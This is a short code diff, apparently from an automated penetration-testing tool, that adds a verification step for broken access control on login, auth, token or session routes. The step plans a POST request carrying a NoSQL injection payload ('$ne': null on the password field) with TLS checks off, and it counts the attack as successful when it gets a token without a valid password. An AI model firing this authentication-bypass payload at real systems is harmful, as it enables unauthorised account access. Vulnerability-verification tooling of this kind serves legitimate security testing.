@@ -292,6 +292,27 @@ def _phase4_verification_plan(
             "success_condition": "HTTP response contains command execution proof",
         }
     if vuln_type == "broken_access_control" and service in {"http", "https"}:
+        details_text = f"{endpoint} {vuln.get('details') or ''} {vuln.get('description') or ''}".casefold()
+        is_auth_route = bool(
+            re.search(r"/(?:login|signin|auth|token|session)\b", endpoint.casefold())
+            or "auth-bypass" in details_text
+            or "auth bypass" in details_text
+            or "post /login" in details_text
+        )
+        if is_auth_route:
+            return {
+                "tool": "http_request", "target": ip, "port": http_port,
+                "endpoint": endpoint,
+                "allowed_methods": ("POST", "GET", "PATCH", "PUT"),
+                "args_hint": {
+                    "url": url, "method": "POST",
+                    "headers": {"Content-Type": "application/json"},
+                    "body": '{"password":{"$ne":null}}',
+                    "follow_redirects": False, "verify_tls": False,
+                },
+                "require_body": True,
+                "success_condition": "HTTP POST auth-bypass probe obtains an access_token/session without valid password",
+            }
         return {
             "tool": "http_request", "target": ip, "port": http_port,
             "endpoint": endpoint,
